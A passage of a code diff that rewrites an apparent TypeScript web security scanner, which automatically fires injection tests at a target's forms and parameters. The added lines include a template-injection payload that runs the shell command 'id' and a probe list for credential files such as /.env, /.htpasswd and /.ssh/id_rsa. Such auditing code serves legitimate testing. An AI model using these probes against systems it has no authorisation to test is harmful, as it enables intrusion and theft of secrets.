+  { payload: '{php}echo `id`;{/php}', engine: 'smarty', expected: 'uid=' },
+  
+  // Mako / Python
+  { payload: '${7*7}', engine: 'mako', expected: '49' },
+  { payload: '<%= 7*7 %>', engine: 'erb', expected: '49' },
+  
+  // Generic detection
+  { payload: '${{7*7}}', engine: 'generic', expected: '49' },
+  { payload: '#{7*7}', engine: 'generic', expected: '49' },
+];
+
+// Security Headers Configuration
+const SECURITY_HEADERS = [
+  { header: 'Strict-Transport-Security', shortName: 'HSTS', severity: 'HIGH', description: 'HTTP Strict Transport Security enforces secure connections' },
+  { header: 'Content-Security-Policy', shortName: 'CSP', severity: 'HIGH', description: 'Content Security Policy helps prevent XSS attacks' },
+  { header: 'X-Frame-Options', shortName: 'XFO', severity: 'MEDIUM', description: 'Protects against clickjacking attacks' },
+  { header: 'X-Content-Type-Options', shortName: 'XCTO', severity: 'LOW', description: 'Prevents MIME sniffing' },
+  { header: 'X-XSS-Protection', shortName: 'XXSSP', severity: 'LOW', description: 'Built-in XSS filter (deprecated but still useful)' },
+  { header: 'Referrer-Policy', shortName: 'RP', severity: 'LOW', description: 'Controls referrer information in links' },
+  { header: 'Permissions-Policy', shortName: 'PP', severity: 'MEDIUM', description: 'Controls browser features access' },
+  { header: 'Cross-Origin-Opener-Policy', shortName: 'COOP', severity: 'LOW', description: 'Isolate browsing contexts' },
+  { header: 'Cross-Origin-Embedder-Policy', shortName: 'COEP', severity: 'LOW', description: 'Control resource embedding' },
+  { header: 'Cross-Origin-Resource-Policy', shortName: 'CORP', severity: 'LOW', description: 'Control cross-origin resource sharing' },
+  { header: 'Cache-Control', shortName: 'CC', severity: 'INFO', description: 'Caching directives' },
+  { header: 'Pragma', shortName: 'PRAGMA', severity: 'INFO', description: 'HTTP/1.0 caching directive' },
+];
+
+// Information disclosure paths
+const DISCLOSURE_PATHS = [
+  { path: '/.git/config', name: 'Git Config', severity: 'HIGH' },
+  { path: '/.git/HEAD', name: 'Git HEAD', severity: 'HIGH' },
+  { path: '/.svn/entries', name: 'SVN Entries', severity: 'HIGH' },
+  { path: '/.env', name: 'Env File', severity: 'CRITICAL' },
+  { path: '/.env.backup', name: 'Env Backup', severity: 'CRITICAL' },
+  { path: '/.htaccess', name: 'HTAccess', severity: 'MEDIUM' },
+  { path: '/.htpasswd', name: 'HTPasswd', severity: 'CRITICAL' },
+  { path: '/web.config', name: 'Web Config', severity: 'HIGH' },
+  { path: '/robots.txt', name: 'Robots Txt', severity: 'LOW' },
+  { path: '/sitemap.xml', name: 'Sitemap XML', severity: 'INFO' },
+  { path: '/security.txt', name: 'Security Txt', severity: 'INFO' },
+  { path: '/.well-known/security.txt', name: 'Well-Known Security', severity: 'INFO' },
+  { path: '/wp-config.php', name: 'WordPress Config', severity: 'CRITICAL' },
+  { path: '/wp-login.php', name: 'WordPress Login', severity: 'INFO' },
+  { path: '/admin/', name: 'Admin Directory', severity: 'INFO' },
+  { path: '/administrator/', name: 'Joomla Admin', severity: 'INFO' },
+  { path: '/phpmyadmin/', name: 'PhpMyAdmin', severity: 'HIGH' },
+  { path: '/mysql/', name: 'MySQL Admin', severity: 'HIGH' },
+  { path: '/console/', name: 'Console', severity: 'HIGH' },
+  { path: '/actuator', name: 'Spring Actuator', severity: 'HIGH' },
+  { path: '/actuator/env', name: 'Spring Env', severity: 'CRITICAL' },
+  { path: '/api/swagger-ui.html', name: 'Swagger UI', severity: 'INFO' },
+  { path: '/api/docs', name: 'API Docs', severity: 'INFO' },
+  { path: '/server-status', name: 'Apache Status', severity: 'HIGH' },
+  { path: '/server-info', name: 'Apache Info', severity: 'HIGH' },
+  { path: '/.DS_Store', name: 'DS Store', severity: 'LOW' },
+  { path: '/backup.sql', name: 'SQL Backup', severity: 'CRITICAL' },
+  { path: '/database.sql', name: 'Database Dump', severity: 'CRITICAL' },
+  { path: '/db.sql', name: 'DB Dump', severity: 'CRITICAL' },
+  { path: '/dump.sql', name: 'SQL Dump', severity: 'CRITICAL' },
+  { path: '/debug/', name: 'Debug Dir', severity: 'MEDIUM' },
+  { path: '/test/', name: 'Test Dir', severity: 'LOW' },
+  { path: '/tmp/', name: 'Tmp Dir', severity: 'LOW' },
+  { path: '/temp/', name: 'Temp Dir', severity: 'LOW' },
+  { path: '/logs/', name: 'Logs Dir', severity: 'MEDIUM' },
+  { path: '/log/', name: 'Log Dir', severity: 'MEDIUM' },
+  { path: '/.bash_history', name: 'Bash History', severity: 'CRITICAL' },
+  { path: '/.ssh/id_rsa', name: 'SSH Private Key', severity: 'CRITICAL' },
+  { path: '/package.json', name: 'Package Json', severity: 'LOW' },
+  { path: '/composer.json', name: 'Composer Json', severity: 'LOW' },
+  { path: '/Gemfile', name: 'Gemfile', severity: 'LOW' },
+  { path: '/pom.xml', name: 'Maven POM', severity: 'LOW' },
+  { path: '/WEB-INF/web.xml', name: 'Web XML', severity: 'HIGH' },
+];
+
+// Technology fingerprints
+const TECHNOLOGY_FINGERPRINTS = [
+  // CMS
+  { pattern: /wp-content|wordpress|wp-includes/i, name: 'WordPress', category: 'CMS' },
+  { pattern: /Drupal/i, name: 'Drupal', category: 'CMS' },
+  { pattern: /Joomla/i, name: 'Joomla', category: 'CMS' },
+  { pattern: /Magento/i, name: 'Magento', category: 'E-commerce' },
+  { pattern: /Shopify/i, name: 'Shopify', category: 'E-commerce' },
+  { pattern: /woocommerce/i, name: 'WooCommerce', category: 'E-commerce' },
+  { pattern: /prestashop/i, name: 'PrestaShop', category: 'E-commerce' },
+  
+  // Frameworks
+  { pattern: /react/i, name: 'React', category: 'Framework' },
+  { pattern: /angular/i, name: 'Angular', category: 'Framework' },
+  { pattern: /vue\.js/i, name: 'Vue.js', category: 'Framework' },
+  { pattern: /jquery/i, name: 'jQuery', category: 'Library' },
+  { pattern: /next\.js/i, name: 'Next.js', category: 'Framework' },
+  { pattern: /nuxt\.js/i, name: 'Nuxt.js', category: 'Framework' },
+  { pattern: /express/i, name: 'Express.js', category: 'Framework' },
+  { pattern: /django/i, name: 'Django', category: 'Framework' },
+  { pattern: /flask/i, name: 'Flask', category: 'Framework' },
+  { pattern: /rails/i, name: 'Ruby on Rails', category: 'Framework' },
+  { pattern: /laravel/i, name: 'Laravel', category: 'Framework' },
+  { pattern: /spring/i, name: 'Spring', category: 'Framework' },
+  { pattern: /asp\.net/i, name: 'ASP.NET', category: 'Framework' },
+  { pattern: /php/i, name: 'PHP', category: 'Language' },
+  
+  // Servers
+  { pattern: /nginx/i, name: 'Nginx', category: 'Server' },
+  { pattern: /apache/i, name: 'Apache', category: 'Server' },
+  { pattern: /iis/i, name: 'IIS', category: 'Server' },
+  { pattern: /cloudflare/i, name: 'Cloudflare', category: 'CDN' },
+  { pattern: /aws/i, name: 'AWS', category: 'Cloud' },
+  { pattern: /google/i, name: 'Google Cloud', category: 'Cloud' },
+  { pattern: /azure/i, name: 'Azure', category: 'Cloud' },
+  
+  // Libraries
+  { pattern: /bootstrap/i, name: 'Bootstrap', category: 'UI Library' },
+  { pattern: /tailwindcss/i, name: 'Tailwind CSS', category: 'CSS Framework' },
+  { pattern: /font-awesome/i, name: 'Font Awesome', category: 'Icon Library' },
+  { pattern: /jquery.*ui/i, name: 'jQuery UI', category: 'UI Library' },
+  { pattern: /chart\.js/i, name: 'Chart.js', category: 'Chart Library' },
+  { pattern: /d3/i, name: 'D3.js', category: 'Visualization' },
+  { pattern: /bootstrap-icons/i, name: 'Bootstrap Icons', category: 'Icon Library' },
 ];
 
 // ============================================================================
-// ERROR PATTERNS FOR DETECTION
+// PROFESSIONAL WEB SCANNER CLASS
 // ============================================================================
 
-const SQL_ERROR_PATTERNS = [
-  /SQL syntax.*MySQL/i,
-  /Warning.*mysql_/i,
-  /PostgreSQL.*ERROR/i,
-  /Microsoft SQL Server.*error/i,
-  /ORA-\d{5}/i,
-  /SQLite.*error/i,
-  /System\.Data\.SqlClient/i,
-  /PSQLException/i,
-  /Syntax error.*near/i,
-  /unclosed quotation mark/i,
-  /mysql_fetch_array\(\)/i,
-  /valid MySQL result/i,
-  /ODBC SQL Server Driver/i,
-  /JDBC.*SQLException/i,
-  /SQLite3::query/i,
-  /pg_query\(\)/i,
-  /Warning.*pg_/i,
-  /Warning.*mysqli_/i,
-  /Warning.*pdo_/i,
-  /mssql_query\(\)/i,
-  /mysql_num_rows\(\)/i,
-  /Unclosed quotation/i,
-  /SQLSTATE\[/i,
-];
+export class ProfessionalWebScanner extends EventEmitter {
+  private config: Required<WebScanConfig>;
+  private client: HttpClient;
+  private cancelled = false;
+  private findings: VulnerabilityFinding[] = [];
+  private crawledPages: CrawledPage[] = [];
+  private discoveredTechnologies: Set<string> = new Set();
 
-const XSS_INDICATORS = [
-  /<script[^>]*>.*?<\/script>/is,
-  /on(error|load|click|mouse|focus|blur|key|submit|change|input)[^=]*=/i,
-  /javascript:/i,
-  /expression\s*\(/i,
-  /vbscript:/i,
-  /data:\s*text\/html/i,
-  /<iframe[^>]*src\s*=\s*["']?javascript:/i,
-  /<svg[^>]*onload/i,
-  /<img[^>]*onerror/i,
-  /<body[^>]*onload/i,
-];
+  constructor(config: WebScanConfig) {
+    super();
 
-// ============================================================================
-// CUSTOM HTTP CLIENT
-// ============================================================================
+    this.config = {
+      targetUrl: config.targetUrl,
+      maxDepth: config.maxDepth ?? 3,
+      maxUrls: config.maxUrls ?? 50,
+      enableSqli: config.enableSqli ?? true,
+      enableXss: config.enableXss ?? true,
+      enableSsrf: config.enableSsrf ?? true,
+      enablePathTraversal: config.enablePathTraversal ?? true,
+      enableCommandInjection: config.enableCommandInjection ?? true,
+      enableXxe: config.enableXxe ?? true,
+      enableSsti: config.enableSsti ?? true,
+      enableHeaderAnalysis: config.enableHeaderAnalysis ?? true,
+      enableInfoDisclosure: config.enableInfoDisclosure ?? true,
+      rateLimitMs: config.rateLimitMs ?? 100,
+      timeout: config.timeout ?? 10000,
+      userAgent: config.userAgent ?? 'SecAuditBot/2.0',
+      followRedirects: config.followRedirects ?? false,
+      cookies: config.cookies ?? '',
+      headers: config.headers ?? {},
+    };
 
-interface HttpResponse {
-  status: number;
-  statusText: string;
-  headers: Record<string, string>;
-  body: string;
-  responseTime: number;
-  redirectedUrl?: string;
-}
-
-class NativeHttpClient {
-  private agent: Agent;
-  private defaultTimeout: number;
-
-  constructor(timeout: number = 30000) {
-    this.agent = new Agent({
-      keepAlive: true,
-      maxSockets: 50,
-      keepAliveMsecs: 30000,
-    });
-    this.defaultTimeout = timeout;
+    this.client = new HttpClient(this.config);
   }
 
   /**
-   * Make HTTP/HTTPS request using native Node.js modules
+   * Execute full web security scan
    */
-  async request(options: RequestOptions | string, body?: string): Promise<HttpResponse> {
-    return new Promise((resolve, reject) => {
-      const startTime = Date.now();
-      
-      // Parse URL if string provided
-      let opts: RequestOptions;
-      if (typeof options === 'string') {
-        const parsedUrl = new URL(options);
-        opts = {
-          hostname: parsedUrl.hostname,
-          port: parsedUrl.port || (parsedUrl.protocol === 'https:' ? 443 : 80),
-          path: parsedUrl.pathname + parsedUrl.search,
-          method: 'GET',
-          headers: {},
-          protocol: parsedUrl.protocol,
-        };
-      } else {
-        opts = options;
+  async scan(): Promise<VulnerabilityFinding[]> {
+    const startTime = new Date();
+    this.findings = [];
+    this.crawledPages = [];
+    this.discoveredTechnologies.clear();
+    this.cancelled = false;
+
+    try {
+      this.emit('progress', this.createProgress('Initializing', 0, 'Starting scan...'));
+
+      // Phase 1: Initial Request & Header Analysis
+      this.emit('progress', this.createProgress('Initial Analysis', 5, 'Fetching target...'));
+      const initialResponse = await this.client.get(this.config.targetUrl);
+      const crawledPage = this.parsePage(initialResponse, this.config.targetUrl);
+      this.crawledPages.push(crawledPage);
+
+      // Phase 2: Technology Fingerprinting
+      this.emit('progress', this.createProgress('Fingerprinting', 15, 'Detecting technologies...'));
+      await this.detectTechnologies(initialResponse, crawledPage);
+
+      // Phase 3: Security Headers Analysis
+      if (this.config.enableHeaderAnalysis) {
+        this.emit('progress', this.createProgress('Header Analysis', 20, 'Analyzing security headers...'));
+        await this.analyzeSecurityHeaders(initialResponse);
       }
 
-      // Set defaults
-      opts.timeout = opts.timeout || this.defaultTimeout;
-      opts.headers = opts.headers || {};
+      // Phase 4: Information Disclosure Check
+      if (this.config.enableInfoDisclosure) {
+        this.emit('progress', this.createProgress('Information Disclosure', 30, 'Checking for sensitive files...'));
+        await this.checkInformationDisclosure();
+      }
 
-      // Choose http or https
-      const requestFn = opts.protocol?.includes('https') ? httpsRequest : httpRequest;
-
-      const req = requestFn(opts, (res: IncomingMessage) => {
-        let data = '';
-        
-        res.on('data', (chunk) => {
-          data += chunk.toString();
+      // Phase 5: Crawl & Scan Forms
+      this.emit('progress', this.createProgress('Vulnerability Scanning', 40, 'Scanning forms and parameters...'));
+      
+      if (crawledPage.forms.length > 0) {
+        for (let i = 0; i < crawledPage.forms.length; i++) {
+          if (this.cancelled) break;
           
-          // Limit response size
-          if (data.length > 10 * 1024 * 1024) { // 10MB limit
-            req.destroy(new Error('Response too large'));
+          const form = crawledPage.forms[i];
+          const formUrl = new URL(form.action || this.config.targetUrl, this.config.targetUrl).href;
+          
+          this.emit('progress', this.createProgress(
+            'Vulnerability Scanning',
+            40 + ((i / crawledPage.forms.length) * 40),
+            `Scanning form ${i + 1}/${crawledPage.forms.length}`
+          ));
+
+          // Test each input field
+          for (const input of form.inputs) {
+            if (this.cancelled) break;
+            
+            if (this.config.enableSqli) {
+              await this.testSqlInjection(formUrl, form.method, input.name);
+            }
+            if (this.config.enableXss) {
+              await this.testXss(formUrl, form.method, input.name);
+            }
+            if (this.config.enablePathTraversal) {
+              await this.testPathTraversal(formUrl, form.method, input.name);
+            }
+            if (this.config.enableCommandInjection) {
+              await this.testCommandInjection(formUrl, form.method, input.name);
+            }
+            if (this.config.enableSsti) {
+              await this.testSsti(formUrl, form.method, input.name);
+            }
+            
+            // Rate limiting
+            if (this.config.rateLimitMs > 0) {
+              await this.sleep(this.config.rateLimitMs);
+            }
           }
-        });
-
-        res.on('end', () => {
-          resolve({
-            status: res.statusCode || 0,
-            statusText: res.statusMessage || '',
-            headers: res.headers as Record<string, string>,
-            body: data,
-            responseTime: Date.now() - startTime,
-            redirectedUrl: res.headers.location,
-          });
-        });
-      });
-
-      req.on('error', (err) => {
-        reject(err);
-      });
-
-      req.on('timeout', () => {
-        req.destroy(new Error('Request timeout'));
-      });
-
-      // Write body if present
-      if (body) {
-        req.write(body);
-      }
-
-      req.end();
-    });
-  }
-
-  /**
-   * GET request shorthand
-   */
-  async get(url: string, headers?: Record<string, string>): Promise<HttpResponse> {
-    const parsedUrl = new URL(url);
-    return this.request({
-      hostname: parsedUrl.hostname,
-      port: parsedUrl.port || (parsedUrl.protocol === 'https:' ? 443 : 80),
-      path: parsedUrl.pathname + parsedUrl.search,
-      method: 'GET',
-      headers: {
-        'User-Agent': 'SecAuditBot/1.0 (Security Audit Platform)',
-        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
-        ...headers,
-      },
-    });
-  }
-
-  /**
-   * POST request shorthand
-   */
-  async post(url: string, body: string, headers?: Record<string, string>): Promise<HttpResponse> {
-    const parsedUrl = new URL(url);
-    return this.request({
-      hostname: parsedUrl.hostname,
-      port: parsedUrl.port || (parsedUrl.protocol === 'https:' ? 443 : 80),
-      path: parsedUrl.pathname + parsedUrl.search,
-      method: 'POST',
-      headers: {
-        'User-Agent': 'SecAuditBot/1.0 (Security Audit Platform)',
-        'Content-Type': 'application/x-www-form-urlencoded',
-        'Content-Length': Buffer.byteLength(body),
-        ...headers,
-      },
-    }, body);
-  }
-
-  destroy(): void {
-    this.agent.destroy();
-  }
-}
-
-// ============================================================================
-// HTML PARSER (Lightweight)
-// ============================================================================
-
-class LightweightHtmlParser {
-  static parseForms(html: string, baseUrl: string): FormDefinition[] {
-    const forms: FormDefinition[] = [];
-    
-    // Match form tags with their attributes
-    const formRegex = /<form[^>]*>([\s\S]*?)<\/form>/gi;
-    let formMatch;
-
-    while ((formMatch = formRegex.exec(html)) !== null) {
-      const formTag = formMatch[0];
-      const formBody = formMatch[1];
-      
-      // Extract form attributes
-      const actionMatch = formTag.match(/action=["']([^"']*)["']/i);
-      const methodMatch = formTag.match(/method=["']?((?:GET|POST)["'])?/i);
-      const idMatch = formTag.match(/id=["']([^"']*)["']/i);
-      const nameMatch = formTag.match(/name=["']([^"']*)["']/i);
-
-      // Extract input fields
-      const fields: FormField[] = [];
-      const fieldRegex = /<(?:input|textarea|select|button)[^>]*>/gi;
-      let fieldMatch;
-
-      while ((fieldMatch = fieldRegex.exec(formBody)) !== null) {
-        const fieldTag = fieldMatch[0];
-        const fieldName = fieldTag.match(/name=["']([^"']*)["']/i);
-        const fieldType = fieldTag.match(/type=["']([^"']*)["']/i);
-        const fieldValue = fieldTag.match(/value=["']([^"']*)["']/i);
-
-        if (fieldName && fieldName[1]) {
-          fields.push({
-            name: fieldName[1],
-            type: fieldType ? fieldType[1] : 'text',
-            value: fieldValue ? fieldValue[1] : undefined,
-          });
         }
       }
 
+      // Phase 6: URL Parameter Scanning
+      const urlParams = this.extractUrlParams(this.config.targetUrl);
+      if (urlParams.length > 0) {
+        for (const param of urlParams) {
+          if (this.cancelled) break;
+          
+          if (this.config.enableSqli) {
+            await this.testSqlInjection(this.config.targetUrl, 'GET', param);
+          }
+          if (this.config.enableXss) {
+            await this.testXss(this.config.targetUrl, 'GET', param);
+          }
+          if (this.config.enableSsrf) {
+            await this.testSsrf(this.config.targetUrl, 'GET', param);
+          }
+        }
+      }
+
+      // Phase 7: Generate Summary
+      this.emit('progress', this.createProgress('Complete', 100, 'Scan complete!'));
+
+      const endTime = new Date();
+      this.emit('complete', {
+        targetUrl: this.config.targetUrl,
+        startTime,
+        endTime,
+        duration: endTime.getTime() - startTime.getTime(),
+        pagesScanned: this.crawledPages.length,
+        findings: this.findings,
+        technologies: [...this.discoveredTechnologies],
+        summary: this.generateSummary(),
+      });
+
+      return this.findings;
+
+    } catch (error: any) {
+      this.emit('error', { error: error.message, stack: error.stack });
+      throw error;
+    }
+  }
+
+  /**
+   * Crawl website and discover pages
+   */
+  async crawl(): Promise<CrawledPage[]> {
+    const visited = new Set<string>();
+    const queue: string[] = [this.config.targetUrl];
+    const pages: CrawledPage[] = [];
+
+    while (queue.length > 0 && pages.length < this.config.maxUrls) {
+      if (this.cancelled) break;
+
+      const url = queue.shift()!;
+      if (visited.has(url)) continue;
+      visited.add(url);
+
+      try {
+        const response = await this.client.get(url);
+        const page = this.parsePage(response, url);
+        page.links.forEach(link => {
+          if (!visited.has(link) && this.isSameOrigin(link, this.config.targetUrl)) {
+            queue.push(link);
+          }
+        });
+
+        pages.push(page);
+        this.emit('crawled', page);
+      } catch (error) {
+        // Skip failed URLs
+      }
+
+      if (this.config.rateLimitMs > 0) {
+        await this.sleep(this.config.rateLimitMs);
+      }
+    }
+
+    return pages;
+  }
+
+  /**
+   * Cancel running scan
+   */
+  cancel(): void {
+    this.cancelled = true;
+    this.emit('cancelled');
+  }
+
+  /**
+   * Get current scan status
+   */
+  getStatus(): { isRunning: boolean; findingsCount: number; pagesScanned: number } {
+    return {
+      isRunning: !this.cancelled,
+      findingsCount: this.findings.length,
+      pagesScanned: this.crawledPages.length,
+    };
+  }
+
+  // ==========================================================================
+  // PRIVATE METHODS - PARSING
+  // ==========================================================================
+
+  private parsePage(response: HttpResponse, url: string): CrawledPage {
+    const forms = this.extractForms(response.body, url);
+    const links = this.extractLinks(response.body, url);
+    const comments = this.extractComments(response.body);
+    
+    return {
+      url,
+      statusCode: response.status,
+      contentType: response.headers['content-type'] || 'unknown',
+      headers: response.headers,
+      forms,
+      links,
+      comments,
+      technologies: [],
+      timestamp: new Date(),
+    };
+  }
+
+  private extractForms(html: string, baseUrl: string): FormDefinition[] {
+    const forms: FormDefinition[] = [];
+    const formRegex = /<form[^>]*>([\s\S]*?)<\/form>/gi;
+    let match;
+
+    while ((match = formRegex.exec(html)) !== null) {
+      const formHtml = match[1];
+      const attrs = this.parseAttributes(match[0]);
+      const inputs = this.extractInputs(formHtml);
+
       forms.push({
-        action: actionMatch ? this.resolveUrl(actionMatch[1], baseUrl) : baseUrl,
-        method: (methodMatch ? methodMatch[1].toUpperCase() : 'GET') as 'GET' | 'POST',
-        fields,
-        id: idMatch ? idMatch[1] : undefined,
-        name: nameMatch ? nameMatch[1] : undefined,
+        action: attrs.action ? new URL(attrs.action, baseUrl).href : baseUrl,
+        method: (attrs.method || 'GET').toUpperCase(),
+        inputs,
+        enctype: attrs.enctype,
       });
     }
 
     return forms;
   }
 
-  static parseLinks(html: string, baseUrl: string): string[] {
-    const links: Set<string> = new Set();
-    
-    // Match href attributes
-    const hrefRegex = /href=["']([^"']+)["']/gi;
+  private extractInputs(html: string): FormInput[] {
+    const inputs: FormInput[] = [];
+    const inputRegex = /<(input|textarea|select)[^>]*>/gi;
     let match;
 
-    while ((match = hrefRegex.exec(html)) !== null) {
-      const href = match[1];
-      
-      // Skip javascript:, mailto:, tel:, # anchors
-      if (!href.match(/^(javascript|mailto|tel|#|data):/i)) {
-        links.add(this.resolveUrl(href, baseUrl));
-      }
+    while ((match = inputRegex.exec(html)) !== null) {
+      const attrs = this.parseAttributes(match[0]);
+      inputs.push({
+        name: attrs.name || attrs.id || '',
+        type: attrs.type || (match[1].toLowerCase() === 'textarea' ? 'textarea' : 'text'),
+        value: attrs.value,
+      });
     }
 
-    // Match src attributes (for potential navigation)
-    const srcRegex = /src=["']([^"']+)["']/gi;
-    while ((match = srcRegex.exec(html)) !== null) {
-      const src = match[1];
-      if (src.match(/\.(htm|html|php|asp|aspx|jsp)$/i)) {
-        links.add(this.resolveUrl(src, baseUrl));
-      }
-    }
-
-    return Array.from(links);
+    return inputs;
   }
 
-  static extractParameters(url: string): ParameterDefinition[] {
-    const params: ParameterDefinition[] = [];
-    
+  private extractLinks(html: string, baseUrl: string): string[] {
+    const links: string[] = [];
+    const linkRegex = /href=["']([^"']+)["']/gi;
+    let match;
+
+    while ((match = linkRegex.exec(html)) !== null) {
+      try {
+        const href = match[1];
+        if (!href.startsWith('#') && !href.startsWith('javascript:') && !href.startsWith('mailto:')) {
+          const absoluteUrl = new URL(href, baseUrl).href;
+          if (absoluteUrl.startsWith(baseUrl.substring(0, baseUrl.indexOf('/', 8)))) {
+            links.push(absoluteUrl);
+          }
+        }
+      } catch (e) {
+        // Invalid URL
+      }
+    }
+
+    return [...new Set(links)];
+  }
+
+  private extractComments(html: string): string[] {
+    const comments: string[] = [];
+    const commentRegex = /<!--([\s\S]*?)-->/g;
+    let match;
+
+    while ((match = commentRegex.exec(html)) !== null) {
+      comments.push(match[1].trim());
+    }
+
+    return comments;
+  }
+
+  private parseAttributes(tag: string): Record<string, string> {
+    const attrs: Record<string, string> = {};
+    const attrRegex = /(\w+)=["']([^"']*)["']/g;
+    let match;
+
+    while ((match = attrRegex.exec(tag)) !== null) {
+      attrs[match[1]] = match[2];
+    }
+
+    return attrs;
+  }
+
+  private extractUrlParams(url: string): string[] {
     try {
       const parsedUrl = new URL(url);
-      
-      for (const [key] of parsedUrl.searchParams.entries()) {
-        params.push({
-          name: key,
-          location: 'query',
-          type: 'string',
-        });
-      }
+      return [...parsedUrl.searchParams.keys()];
     } catch {
-      // Invalid URL
+      return [];
     }
-
-    return params;
   }
 
-  static detectTechnologies(headers: Record<string, string>, html: string): string[] {
-    const techs: string[] = [];
-
-    // Server header
-    const server = headers['server']?.toLowerCase() || '';
-    if (server.includes('apache')) techs.push('Apache');
-    if (server.includes('nginx')) techs.push('nginx');
-    if (server.includes('iis')) techs.push('IIS');
-    if (server.includes('cloudflare')) techs.push('Cloudflare');
-
-    // X-Powered-By header
-    const poweredBy = headers['x-powered-by']?.toLowerCase() || '';
-    if (poweredBy.includes('express')) techs.push('Express.js');
-    if (poweredBy.includes('php')) techs.push('PHP');
-    if (poweredBy.includes('asp.net')) techs.push('ASP.NET');
-    if (poweredBy.includes('next.js')) techs.push('Next.js');
-
-    // HTML meta tags
-    if (html.includes('wp-content')) techs.push('WordPress');
-    if (html.includes('woocommerce')) techs.push('WooCommerce');
-    if (html.includes('react')) techs.push('React');
-    if (html.includes('angular')) techs.push('Angular');
-    if (html.includes('vue')) techs.push('Vue.js');
-    if (html.includes('jquery')) techs.push('jQuery');
-    if (html.includes('bootstrap')) techs.push('Bootstrap');
-    if (html.includes('laravel')) techs.push('Laravel');
-    if (html.includes('django')) techs.push('Django');
-    if (html.includes('rails')) techs.push('Ruby on Rails');
-    if (html.includes('drupal')) techs.push('Drupal');
-    if (html.includes('joomla')) techs.push('Joomla');
-
-    // Script sources
-    const scriptRegex = /src=["']([^"']*?(?:jquery|react|angular|vue|bootstrap)[^"']*)["']/gi;
-    let scriptMatch;
-    while ((scriptMatch = scriptRegex.exec(html)) !== null) {
-      const lib = scriptMatch[1].match(/(jquery|react|angular|vue|bootstrap)/i);
-      if (lib && !techs.some(t => t.toLowerCase().includes(lib[1].toLowerCase()))) {
-        techs.push(lib[1].charAt(0).toUpperCase() + lib[1].slice(1));
-      }
-    }
-
-    return [...new Set(techs)];
-  }
-
-  static analyzeSecurityHeaders(headers: Record<string, string>): SecurityHeaders {
-    const h = Object.keys(headers).reduce((acc, key) => {
-      acc[key.toLowerCase()] = headers[key];
-      return acc;
-    }, {} as Record<string, string>);
-
-    return {
-      'strict-transport-security': !!h['strict-transport-security'],
-      'x-content-type-options': !!h['x-content-type-options'],
-      'x-frame-options': !!h['x-frame-options'],
-      'x-xss-protection': !!h['x-xss-protection'],
-      'content-security-policy': !!h['content-security-policy'],
-      'referrer-policy': !!h['referrer-policy'],
-      'permissions-policy': !!h['permissions-policy'] || !!h['feature-policy'],
-      'cross-origin-opener-policy': !!h['cross-origin-opener-policy'],
-      'cross-origin-resource-policy': !!h['cross-origin-resource-policy'],
-      'cache-control': !!h['cache-control'],
-      raw: h,
-    };
-  }
-
-  static parseCookies(headers: Record<string, string>): CookieDefinition[] {
-    const cookies: CookieDefinition[] = [];
-    const setCookieHeaders = headers['set-cookie'];
-
-    if (!setCookieHeaders) return cookies;
-
-    const cookieArray = Array.isArray(setCookieHeaders) ? setCookieHeaders : [setCookieHeaders];
-
-    for (const cookieStr of cookieArray) {
-      const parts = cookieStr.split(';');
-      const [nameValue, ...attrs] = parts;
-      const [name, value] = nameValue.split('=');
-
-      const cookie: CookieDefinition = {
-        name: name?.trim(),
-        value: value?.trim(),
-        httpOnly: attrs.some(a => a.trim().toLowerCase() === 'httponly'),
-        secure: attrs.some(a => a.trim().toLowerCase() === 'secure'),
-        sameSite: attrs.find(a => a.trim().toLowerCase().startsWith('samesite'))
-          ?.split('=')[1]?.trim() || 'None',
-      };
-
-      cookies.push(cookie);
-    }
-
-    return cookies;
-  }
-
-  private static resolveUrl(url: string, base: string): string {
+  private isSameOrigin(url1: string, url2: string): boolean {
     try {
-      return new URL(url, base).href;
-    } catch {
-      return url;
-    }
-  }
-}
-
-// ============================================================================
-// MAIN WEB SCANNER CLASS
-// ============================================================================
-
-export class NativeWebScanner extends EventEmitter {
-  private config: Required<WebScanConfig>;
-  private httpClient: NativeHttpClient;
-  private isRunning: boolean = false;
-  private isCancelled: boolean = false;
-  private visitedUrls: Set<string> = new Set();
-  private findings: VulnerabilityFinding[] = [];
-  private crawlResults: Map<string, CrawlResult> = new Map();
-
-  constructor(config: WebScanConfig = {}) {
-    super();
-    this.config = {
-      maxUrls: config.maxUrls ?? 100,
-      maxDepth: config.maxDepth ?? 3,
-      timeout: config.timeout ?? 15000,
-      delay: config.delay ?? 100,
-      followRedirects: config.followRedirects ?? true,
-      userAgent: config.userAgent ?? 'SecAuditBot/1.0 (Security Audit Platform)',
-      enableSqli: config.enableSqli ?? true,
-      enableXss: config.enableXss ?? true,
-      enableSsrf: config.enableSsrf ?? true,
-      enablePathTraversal: config.enablePathTraversal ?? true,
-      enableHeaderAnalysis: config.enableHeaderAnalysis ?? true,
-      cookies: config.cookies ?? {},
-      scope: config.scope ?? {},
-    };
-
-    this.httpClient = new NativeHttpClient(this.config.timeout);
-  }
-
-  /**
-   * Generate unique finding ID
-   */
-  private generateId(): string {
-    return `vuln-${Date.now()}-${Math.random().toString(36).substr(2, 9)}`;
-  }
-
-  /**
-   * Check if URL is within scope
-   */
-  private isInScope(url: string): boolean {
-    try {
-      const parsedUrl = new URL(url);
-      const hostname = parsedUrl.hostname;
-
-      // Check allowed domains
-      if (this.config.scope.allowedDomains?.length) {
-        const allowed = this.config.scope.allowedDomains.some(
-          domain => hostname === domain || hostname.endsWith(`.${domain}`)
-        );
-        if (!allowed) return false;
-      }
-
-      // Check excluded paths
-      if (this.config.scope.excludedPaths?.length) {
-        const excluded = this.config.scope.excludedPaths.some(
-          path => parsedUrl.pathname.startsWith(path)
-        );
-        if (excluded) return false;
-      }
-
-      return true;
+      const u1 = new URL(url1);
+      const u2 = new URL(url2);
+      return u1.origin === u2.origin;
     } catch {
       return false;
     }
   }
 
-  /**
-   * Crawl a single URL and extract information
-   */
-  private async crawlUrl(url: string, depth: number = 0): Promise<CrawlResult | null> {
-    if (this.isCancelled || !this.isInScope(url) || this.visitedUrls.has(url)) {
-      return null;
+  // ==========================================================================
+  // PRIVATE METHODS - DETECTION ENGINES
+  // ==========================================================================
+
+  private async detectTechnologies(response: HttpResponse, page: CrawledPage): Promise<void> {
+    const content = response.body.toLowerCase();
+    const headers = JSON.stringify(response.headers).toLowerCase();
+
+    for (const tech of TECHNOLOGY_FINGERPRINTS) {
+      if (tech.pattern.test(content) || tech.pattern.test(headers)) {
+        this.discoveredTechnologies.add(tech.name);
+      }
     }
 
-    this.visitedUrls.add(url);
